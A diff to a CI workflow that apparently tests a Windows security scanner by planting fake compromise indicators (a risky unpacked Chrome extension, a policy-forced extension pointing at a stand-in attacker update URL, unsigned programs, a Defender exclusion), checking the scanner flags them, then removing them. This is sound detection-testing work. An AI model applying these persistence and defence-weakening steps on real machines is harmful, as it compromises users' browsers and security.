@@ -111,6 +111,18 @@ jobs:
           $camIp = ($gw -replace '\.\d+$', '.250')
           New-NetNeighbor -InterfaceIndex $if -IPAddress $camIp -LinkLayerAddress '00-BC-99-12-34-56' -State Permanent | Out-Null
           "cam=$camIp" | Add-Content planted.txt
+          # browser and files: an unpacked Chrome extension with cookies/webRequest/debugger in its own profile, an extension forced by
+          # policy from outside the store, an unsigned file new in Downloads, an unsigned program running from C:\Users\Public
+          $ext = 'C:\Users\Public\horus-ext'; New-Item -ItemType Directory -Force $ext | Out-Null
+          '{"name":"Horus Test Extension","version":"1.0","manifest_version":3,"permissions":["cookies","webRequest","debugger"],"host_permissions":["<all_urls>"]}' | Set-Content "$ext\manifest.json"
+          $prof = Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data\Profile 9'; New-Item -ItemType Directory -Force $prof | Out-Null
+          '{"extensions":{"settings":{"hhhhhhhhhhhhhhhhhhhhhhhhhhhhhhhh":{"location":4,"from_webstore":false,"path":"C:\\Users\\Public\\horus-ext"}}}}' | Set-Content "$prof\Secure Preferences"
+          $pol = 'HKCU:\Software\Policies\Google\Chrome\ExtensionInstallForcelist'; New-Item -Force $pol | Out-Null
+          Set-ItemProperty $pol 1 'pppppppppppppppppppppppppppppppp;https://updates.evil.example/u.xml'
+          $dl = Join-Path $env:USERPROFILE 'Downloads'; New-Item -ItemType Directory -Force $dl | Out-Null
+          Copy-Item build/Release/test_core.exe "$dl\horus-test-setup.exe"
+          Copy-Item build/Release/horus-test-sleeper.exe C:\Users\Public\horus-test\sleeper.exe
+          Start-Process C:\Users\Public\horus-test\sleeper.exe -ArgumentList 600
           New-NetFirewallRule -DisplayName "HorusTestFw" -Direction Inbound -Action Allow -Program "C:\Users\Public\horus-test\fw.exe" | Out-Null
           $mp = $null; try { $mp = Get-MpComputerStatus -ErrorAction Stop } catch { }
           if ($mp) { Add-MpPreference -ExclusionPath "$env:TEMP\horus-test-excl"; "defender=1" | Add-Content planted.txt } else { "defender=0" | Add-Content planted.txt }
@@ -219,6 +231,18 @@ jobs:
           $iot = $f.findings | Where-Object { $_.key -eq 'iot-cameras' -and ($_.evidence -join ' ') -match ([regex]::Escape($cam) + '.+Hikvision') }
           if (-not $iot) { Write-Error "Planted camera not named"; exit 1 }
           Write-Host "home devices caught: $cam"
+          # browser extensions, programs running from user folders, recent files
+          Write-Host (Select-String -Path inventory.txt -Pattern '^browser\t').Line
+          Select-String -Path inventory.txt -Pattern '^ext\t' | ForEach-Object { Write-Host $_.Line }
+          $up = $f.findings | Where-Object { $_.key -eq 'extensions-unpacked' -and ($_.evidence -join ' ') -match 'Horus Test Extension' }
+          $rk = $f.findings | Where-Object { $_.key -eq 'risky-extensions' -and ($_.evidence -join ' ') -match 'Horus Test Extension' }
+          $fo = $f.findings | Where-Object { $_.key -eq 'extensions-forced' -and $_.sev -eq 'high' -and $_.ioc }
+          $pr = $f.findings | Where-Object { $_.key -like 'proc:*sleeper.exe' }
+          $re = $f.findings | Where-Object { $_.key -eq 'recent-unsigned' -and ($_.evidence -join ' ') -match 'horus-test-setup\.exe' }
+          foreach ($x in @(@('unpacked extension', $up), @('risky extension', $rk), @('forced extension', $fo), @('running program', $pr), @('recent file', $re))) {
+            if (-not $x[1]) { Write-Error "Not found: $($x[0])"; exit 1 }
+          }
+          Write-Host "browser and files caught"
       - name: Remove test tasks
         if: always()
         shell: pwsh
@@ -229,6 +253,9 @@ jobs:
           sc.exe delete HorusTestDrv 2>$null
           net user HorusTestAdmin /delete 2>$null | Out-Null
           net user Guest /active:no 2>$null | Out-Null
+          Get-Process sleeper -ErrorAction SilentlyContinue | Stop-Process -Force
+          Remove-Item -Recurse -Force 'HKCU:\Software\Policies\Google\Chrome' -ErrorAction SilentlyContinue
+          Remove-Item -Recurse -Force (Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data\Profile 9'), C:\Users\Public\horus-ext, (Join-Path $env:USERPROFILE 'Downloads\horus-test-setup.exe') -ErrorAction SilentlyContinue
           Get-NetNeighbor -LinkLayerAddress '00-BC-99-12-34-56' -ErrorAction SilentlyContinue | Remove-NetNeighbor -Confirm:$false -ErrorAction SilentlyContinue
           $hp = "$env:SystemRoot\System32\drivers\etc\hosts"; (Get-Content $hp) | Where-Object { $_ -notmatch '^127\.0\.0\.1 \S+$' -or $_ -match 'localhost' } | Set-Content $hp
           Set-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet Settings' ProxyEnable 0 -ErrorAction SilentlyContinue
